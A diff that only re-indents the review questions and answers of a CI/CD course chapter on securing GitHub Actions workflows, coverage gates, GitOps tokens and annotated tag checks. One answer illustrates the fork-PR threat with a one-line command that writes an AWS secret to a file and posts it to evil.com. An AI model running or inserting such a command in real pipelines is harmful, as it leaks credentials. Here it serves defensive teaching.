@@ -1492,92 +1492,92 @@ Checklist:
 
 1. **What is the "CI ate my repo" footgun, and what are the three structural
    defences the chapter's workflows use against it?**
-   <details><summary>Show answer</summary>
+    <details><summary>Show answer</summary>
 
-   An untrusted PR (from a fork or external contributor) runs a workflow that
-   has access to secrets: a single `echo $AWS_SECRET > /tmp/x; curl evil.com
-   -d @/tmp/x` step exfiltrates everything the workflow can see. Three
-   defences: (1) the `bookstore-publish` environment on the privileged jobs
-   (sign, push, GitOps PR), with a reviewer and main-only deployments, so their
-   secrets are not released to other branches (the `if:` is only a
-   convenience); fork PRs run lint/test/scan only; (2) workflow-level `permissions:` minimal
-   (`id-token: write` only when needed, default `contents: read`); (3)
-   **don't** use `pull_request_target` against fork code unless the workflow
-   is hardened. That trigger runs in the base repo's context with secrets,
-   which is the exact attack surface. The combination of these three is what
-   makes the workflow safe to expose to public-fork PRs.
+    An untrusted PR (from a fork or external contributor) runs a workflow that
+    has access to secrets: a single `echo $AWS_SECRET > /tmp/x; curl evil.com
+    -d @/tmp/x` step exfiltrates everything the workflow can see. Three
+    defences: (1) the `bookstore-publish` environment on the privileged jobs
+    (sign, push, GitOps PR), with a reviewer and main-only deployments, so their
+    secrets are not released to other branches (the `if:` is only a
+    convenience); fork PRs run lint/test/scan only; (2) workflow-level `permissions:` minimal
+    (`id-token: write` only when needed, default `contents: read`); (3)
+    **don't** use `pull_request_target` against fork code unless the workflow
+    is hardened. That trigger runs in the base repo's context with secrets,
+    which is the exact attack surface. The combination of these three is what
+    makes the workflow safe to expose to public-fork PRs.
 
-   </details>
+    </details>
 
 2. **Why does the chapter argue coverage gates should be *asymmetric* across
    services rather than one cluster-wide threshold?**
-   <details><summary>Show answer</summary>
+    <details><summary>Show answer</summary>
 
-   Risk is asymmetric. payments-worker handles money: a bug is unrecoverable,
-   so 80% coverage on every PR including informational ones is right. orders
-   writes data: 70% on `main` only is right; PRs are advisory. catalog is
-   read-only: no coverage gate, just the race detector. Cargo-culting one
-   threshold (say "80% across the board") trains developers to ignore it: the
-   catalog team adds noise tests to hit the number, the payments team feels
-   the bar is too low, nobody trusts the metric. The chapter's discipline:
-   coverage gates encode a real product decision, calibrated per-service.
+    Risk is asymmetric. payments-worker handles money: a bug is unrecoverable,
+    so 80% coverage on every PR including informational ones is right. orders
+    writes data: 70% on `main` only is right; PRs are advisory. catalog is
+    read-only: no coverage gate, just the race detector. Cargo-culting one
+    threshold (say "80% across the board") trains developers to ignore it: the
+    catalog team adds noise tests to hit the number, the payments team feels
+    the bar is too low, nobody trusts the metric. The chapter's discipline:
+    coverage gates encode a real product decision, calibrated per-service.
 
-   </details>
+    </details>
 
 3. **Why does the GitOps job use a PAT or App token instead of the default
    `GITHUB_TOKEN`, and what would you see if `GITHUB_TOKEN` opened the PR?**
-   <details><summary>Show answer</summary>
+    <details><summary>Show answer</summary>
 
-   Events triggered by `GITHUB_TOKEN` do not start new workflow runs, so a PR
-   it opens gets no `pull_request` checks, and the required checks never run.
-   The GitOps repo's branch protection then waits on checks that never arrive.
-   [07.03](../07-delivery/03-cicd-pipeline.md) runs this and shows the empty
-   check list. A PAT or App token scoped to `contents: write` and
-   `pull-requests: write` on the GitOps repo starts the checks, and it keeps
-   any compromise inside that one repo.
+    Events triggered by `GITHUB_TOKEN` do not start new workflow runs, so a PR
+    it opens gets no `pull_request` checks, and the required checks never run.
+    The GitOps repo's branch protection then waits on checks that never arrive.
+    [07.03](../07-delivery/03-cicd-pipeline.md) runs this and shows the empty
+    check list. A PAT or App token scoped to `contents: write` and
+    `pull-requests: write` on the GitOps repo starts the checks, and it keeps
+    any compromise inside that one repo.
 
-   </details>
+    </details>
 
 4. **Hands-on extension: open a fork PR against the bookstore-platform CI
    workflow. What runs, what doesn't, and what does the run log show?**
-   <details><summary>What you should see</summary>
+    <details><summary>What you should see</summary>
 
-   The lint, test, integration-test, and scan jobs run. They don't need
-   secrets, they need only the public source code. The build-sign-push and
-   update-gitops-pr jobs **skip** because of the `if: github.event_name ==
-   'push' && github.ref == 'refs/heads/main'` guard; the run log shows them
-   with a "skipped" status and a condition that didn't match. Critically, ECR
-   push permissions and the GitOps repo PAT are never used in the fork's run
-   because the jobs that would use them never executed. This is the chapter's
-   structural defence in action. Fork contributors can pass tests and submit
-   PRs without holding any credential the workflow has.
+    The lint, test, integration-test, and scan jobs run. They don't need
+    secrets, they need only the public source code. The build-sign-push and
+    update-gitops-pr jobs **skip** because of the `if: github.event_name ==
+    'push' && github.ref == 'refs/heads/main'` guard; the run log shows them
+    with a "skipped" status and a condition that didn't match. Critically, ECR
+    push permissions and the GitOps repo PAT are never used in the fork's run
+    because the jobs that would use them never executed. This is the chapter's
+    structural defence in action. Fork contributors can pass tests and submit
+    PRs without holding any credential the workflow has.
 
-   </details>
+    </details>
 
 5. **A job checks out, sets up Go and runs three test commands. A second job
    deploys with a secret on its own runner. Which tool fits each, and why?**
-   <details><summary>Show answer</summary>
+    <details><summary>Show answer</summary>
 
-   The test steps are shared steps inside one job, so a composite action
-   fits: the caller runs it as one step. The deploy needs a secret and a
-   different runner. A composite action cannot read secrets and has no jobs,
-   so a reusable workflow fits: it has jobs and can take secrets. The
-   Bookstore already has one, `bookstore-pipeline.yml`.
+    The test steps are shared steps inside one job, so a composite action
+    fits: the caller runs it as one step. The deploy needs a secret and a
+    different runner. A composite action cannot read secrets and has no jobs,
+    so a reusable workflow fits: it has jobs and can take secrets. The
+    Bookstore already has one, `bookstore-pipeline.yml`.
 
-   </details>
+    </details>
 
 6. **What does `tag_matches` refuse, and why must the tag be annotated?**
-   <details><summary>Show answer</summary>
+    <details><summary>Show answer</summary>
 
-   It refuses a tag that is not an annotated tag object, a tag whose message
-   has no `image:` lines, and a tag whose `image:` lines differ from the pins
-   at the tagged commit. Lab step 7 refused `v0.2.1`, whose digest is all
-   zeros. The annotation is what carries the digests, and
-   `%(contents)` reads the tag message. A lightweight tag points straight at
-   a commit and has no message of its own, so the function checks the object
-   type first.
+    It refuses a tag that is not an annotated tag object, a tag whose message
+    has no `image:` lines, and a tag whose `image:` lines differ from the pins
+    at the tagged commit. Lab step 7 refused `v0.2.1`, whose digest is all
+    zeros. The annotation is what carries the digests, and
+    `%(contents)` reads the tag message. A lightweight tag points straight at
+    a commit and has no message of its own, so the function checks the object
+    type first.
 
-   </details>
+    </details>
 
 ## Further reading
 
